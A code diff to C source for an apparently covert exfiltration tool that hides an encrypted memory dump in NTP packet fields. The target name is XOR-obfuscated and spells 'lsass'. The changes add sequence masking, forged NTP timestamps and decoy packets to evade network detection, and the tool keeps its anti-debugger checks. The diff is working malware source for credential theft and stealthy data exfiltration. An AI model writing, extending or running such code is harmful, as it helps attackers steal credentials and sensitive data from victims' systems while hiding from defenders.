@@ -512,39 +512,58 @@ static void write_be32(uint8_t *dst, uint32_t v) {
 static uint32_t g_root_delay = 0x0010;      // ~1ms in NTP fixed-point
 static uint32_t g_root_dispersion = 0x0020; // ~2ms
 
+// Seq obfuscation mask: derived from key so both sides agree
+static uint32_t g_seq_mask = 0;
+static void init_seq_mask(void) {
+    uint8_t nonce[12] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+    uint8_t buf[4] = {0};
+    chacha20_crypt(g_key, nonce, buf, 4);
+    g_seq_mask = ((uint32_t)buf[0] << 24) | ((uint32_t)buf[1] << 16) |
+                 ((uint32_t)buf[2] << 8)  |  (uint32_t)buf[3];
+}
+
+// Simulated NTP state: tracks "last exchange" for realistic Orig/Recv TS
+static uint32_t g_last_server_xmit = 0;
+static uint32_t g_last_recv_ts = 0;
+
 static void BuildNTPPacket(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE]) {
     memset(pkt, 0, 48);
-    // LI=0, VN=4 (NTPv4), Mode=3 (client)
-    pkt[0] = (0 << 6) | (4 << 3) | 3;
-    // Stratum 0 (unspecified, normal for client request)
-    pkt[1] = 0;
-    // Poll interval: log2 seconds matching profile
+    pkt[0] = (0 << 6) | (4 << 3) | 3; // LI=0, VN=4, Mode=3
+    pkt[1] = 0; // stratum 0 (unspecified client)
     pkt[2] = (uint8_t)(g_profile->base_delay_ms >= 64000 ? 7 :
               g_profile->base_delay_ms >= 1000 ? 4 : 2);
-    // Precision: -20 to -24 (realistic for modern OS clocks)
     pkt[3] = (uint8_t)(-(20 + (rand() % 5)) & 0xFF);
 
-    // Root delay: drifts slightly each packet (realistic jitter)
-    g_root_delay += (rand() % 3) - 1; // ±1
+    g_root_delay += (rand() % 3) - 1;
     if (g_root_delay < 0x0008) g_root_delay = 0x0008;
     if (g_root_delay > 0x0040) g_root_delay = 0x0040;
     write_be32(pkt + 4, g_root_delay);
 
-    // Root dispersion: slowly increases (like real client accumulation)
     g_root_dispersion += (rand() % 2);
-    if (g_root_dispersion > 0x0100) g_root_dispersion = 0x0020; // reset
+    if (g_root_dispersion > 0x0100) g_root_dispersion = 0x0020;
     write_be32(pkt + 8, g_root_dispersion);
 
-    // Reference ID: for stratum 0 client, should be 0 or INIT
-    // We leave it 0 (normal for a client that hasn't synced yet)
+    uint32_t now = ntp_now_seconds();
 
-    uint32_t base = ntp_now_seconds();
-    // Ref TS: a few seconds in the past
-    write_be32(pkt + 16, base - (2 + rand() % 10));
-    // Orig TS: zero (first request) or echo of last server xmit (we use 0, normal)
-    // Recv TS: zero (normal for client)
+    // simulate ongoing NTP conversation: all 4 TS fields realistic
+    if (g_last_server_xmit == 0) {
+        // first packet: simulate a previous sync a few minutes ago
+        g_last_server_xmit = now - 60 - (rand() % 120);
+        g_last_recv_ts = g_last_server_xmit + (rand() % 3);
+    }
+
+    // Ref TS: last successful sync (a few seconds/minutes ago)
+    write_be32(pkt + 16, g_last_recv_ts - (rand() % 5));
+    // Orig TS: echo of server's last Transmit TS (standard NTP behavior)
+    write_be32(pkt + 24, g_last_server_xmit);
+    // Recv TS: when we received the last server response
+    write_be32(pkt + 32, g_last_recv_ts);
     // Xmit TS: now
-    write_be32(pkt + 40, base);
+    write_be32(pkt + 40, now);
+
+    // update simulated state for next packet
+    g_last_server_xmit = now;
+    g_last_recv_ts = now;
 
     // fraction fields carry our payload (16 bytes into 4 × 4B fractions)
     memcpy(pkt + 20, payload,      4);  // Ref frac
@@ -553,17 +572,42 @@ static void BuildNTPPacket(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE])
     memcpy(pkt + 44, payload + 12, 4);  // Xmit frac
 }
 
+// Decoy: pure NTP poll with no data, server silently ignores
+static void SendDecoyPacket(void) {
+    uint8_t pkt[48] = {0};
+    pkt[0] = (0 << 6) | (4 << 3) | 3;
+    pkt[1] = 0;
+    pkt[2] = (uint8_t)(g_profile->base_delay_ms >= 64000 ? 7 :
+              g_profile->base_delay_ms >= 1000 ? 4 : 2);
+    pkt[3] = (uint8_t)(-(20 + (rand() % 5)) & 0xFF);
+    write_be32(pkt + 4, g_root_delay);
+    write_be32(pkt + 8, g_root_dispersion);
+
+    uint32_t now = ntp_now_seconds();
+    write_be32(pkt + 16, now - (2 + rand() % 10));
+    write_be32(pkt + 24, g_last_server_xmit);
+    write_be32(pkt + 32, g_last_recv_ts);
+    write_be32(pkt + 40, now);
+
+    // fractions = realistic sub-second noise (not payload)
+    uint32_t frac;
+    frac = (rand() & 0xFFF) << 20; write_be32(pkt + 20, frac);
+    frac = (rand() & 0xFFF) << 20; write_be32(pkt + 28, frac);
+    frac = 0;                       write_be32(pkt + 36, frac);
+    frac = (rand() & 0xFFF) << 20; write_be32(pkt + 44, frac);
+
+    SendRawNTPMulti(pkt);
+}
+
 
 // =======================
 //   SEND DATA FRAGMENT
 // =======================
-// Payload layout (16 bytes, in fraction fields):
-//   [0..3]   = sequence number (big-endian, plaintext)
-//   [4..15]  = encrypted fragment data (12 bytes, ChaCha20 with nonce=seq)
+// Payload: [4B seq XOR mask][12B ChaCha20(data)]
 
 static int SendDataFragment(uint32_t seq, const uint8_t *fragData, int fragLen) {
     uint8_t payload[PAYLOAD_SIZE] = {0};
-    write_be32(payload, seq);
+    write_be32(payload, seq ^ g_seq_mask);
     int cpLen = MIN(fragLen, FRAGMENT_DATA_SIZE);
     if (cpLen > 0) memcpy(payload + 4, fragData, cpLen);
 
@@ -576,15 +620,11 @@ static int SendDataFragment(uint32_t seq, const uint8_t *fragData, int fragLen) 
     return SendRawNTPMulti(pkt);
 }
 
-// =======================
-//   SEND FEC FRAGMENT
-// =======================
-
 static int SendFECFragment(uint32_t block_idx, uint32_t parity_idx,
                            const uint8_t *parityData) {
     uint32_t fec_seq = 0x80000000u | (block_idx * BLOCK_M + parity_idx);
     uint8_t payload[PAYLOAD_SIZE] = {0};
-    write_be32(payload, fec_seq);
+    write_be32(payload, fec_seq ^ g_seq_mask);
     memcpy(payload + 4, parityData, FRAGMENT_DATA_SIZE);
 
     uint8_t nonce[12];
@@ -596,16 +636,15 @@ static int SendFECFragment(uint32_t block_idx, uint32_t parity_idx,
     return SendRawNTPMulti(pkt);
 }
 
-// =======================
-//   SEND HEADER PACKET
-// =======================
-// Header: seq = 0xFFFFFFFF, payload[4..7] = total_fragments, payload[8..11] = total_size
-
 static int SendHeader(uint32_t totalFrags, uint32_t totalSize) {
     uint8_t payload[PAYLOAD_SIZE] = {0};
-    write_be32(payload, 0xFFFFFFFF);
+    write_be32(payload, 0xFFFFFFFF ^ g_seq_mask);
     write_be32(payload + 4, totalFrags);
     write_be32(payload + 8, totalSize);
+
+    uint8_t nonce[12];
+    seq_to_nonce(0xFFFFFFFF, nonce);
+    chacha20_crypt(g_key, nonce, payload + 4, FRAGMENT_DATA_SIZE);
 
     uint8_t pkt[48];
     BuildNTPPacket(pkt, payload);
@@ -638,10 +677,14 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
     DWORD t0 = GetTickCount();
     int sent = 0;
 
-    // --- send data fragments (RFC 5905 timing) ---
+    // --- send data fragments (RFC 5905 timing + decoys) ---
     for (int k = 0; k < totalFrags; k++) {
         if ((k & 0x3FF) == 0) {
             if (CheckDebugger() || TimingCheck()) return 0;
+        }
+        if ((rand() % 100) < 8) {
+            SendDecoyPacket();
+            Sleep(profile_delay_ms(g_profile, sent));
         }
 
         int seq = order[k];
@@ -841,6 +884,7 @@ int main(int argc, char **argv) {
         printf("[!] Invalid key. Provide 64 hex chars (256-bit).\n");
         return 1;
     }
+    init_seq_mask();
 
     // --- find target ---
     wchar_t enc[] = { 'l'^0x13,'s'^0x13,'a'^0x13,'s'^0x13,'s'^0x13,
